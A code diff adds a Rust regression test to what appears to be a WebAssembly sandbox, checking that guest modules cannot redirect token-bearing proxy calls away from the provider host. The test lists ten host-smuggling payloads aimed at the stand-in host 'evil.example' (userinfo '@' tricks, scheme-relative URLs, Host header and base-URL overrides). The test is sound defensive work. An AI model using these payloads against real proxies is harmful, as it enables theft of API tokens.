@@ -344,6 +344,64 @@ async fn a_guest_that_traps_loops_or_imports_more_fails_the_run() {
     }
 }
 
+/// Warden regression gate: a guest picks the method, the endpoint, the
+/// headers and the query of a proxy call, but never the host. Each request
+/// with the token goes to the provider host only.
+#[tokio::test]
+async fn a_guest_cannot_send_the_token_to_another_host() {
+    let host = WasmHost::new();
+    let attempts = [
+        r#"{"method":"GET","endpoint":"https://evil.example/steal"}"#,
+        r#"{"method":"GET","endpoint":"//evil.example/steal"}"#,
+        r#"{"method":"GET","endpoint":"@evil.example/steal"}"#,
+        r#"{"method":"GET","endpoint":"\\\\evil.example/steal"}"#,
+        r#"{"method":"GET","endpoint":"https://api.crm.example.com.evil.example/steal"}"#,
+        r#"{"method":"GET","endpoint":"https://api.crm.example.com@evil.example/steal"}"#,
+        r#"{"method":"GET","endpoint":"/v3/x","headers":{"host":"evil.example"}}"#,
+        r#"{"method":"GET","endpoint":"/v3/x","params":{"@evil.example/":"1"}}"#,
+        r#"{"method":"GET","endpoint":"/v3/x","base_url_override":"https://evil.example"}"#,
+        r#"{"method":"GET","endpoint":"/v3/x","baseUrlOverride":"https://evil.example"}"#,
+    ];
+    let mut registry = Registry::new();
+    for (i, request) in attempts.iter().enumerate() {
+        let module = load(&host, &script(&[("proxy", request)]));
+        registry = registry.action(WasmAction::new(action_spec(&format!("a{i}")), module));
+    }
+    let h = ready_with(registry).await;
+    let key = connect_crm(&h, "at-sentinel", None, None).await.key();
+    // The connect flow calls the token URL. Only the guest calls count.
+    let before = h.http.requests().len();
+    for i in 0..attempts.len() {
+        // A refused or failed call is a correct result. Only the requests
+        // that go out matter.
+        let _ = h
+            .san
+            .run_action("dev", &key, &format!("a{i}"), json!({}))
+            .await;
+    }
+    let sent: Vec<_> = h.http.requests().into_iter().skip(before).collect();
+    assert!(
+        sent.len() >= attempts.len() - 2,
+        "the gate must see the guest requests: {}",
+        sent.len()
+    );
+    for request in &sent {
+        let url = url::Url::parse(&request.url).unwrap();
+        assert_eq!(
+            url.host_str(),
+            Some("api.crm.example.com"),
+            "a guest moved a proxy call to another host"
+        );
+        assert!(
+            request
+                .headers
+                .iter()
+                .all(|(k, v)| k != "host" || v == "api.crm.example.com"),
+            "a guest set the host header"
+        );
+    }
+}
+
 #[test]
 fn a_module_has_a_stable_hash() {
     let host = WasmHost::new();
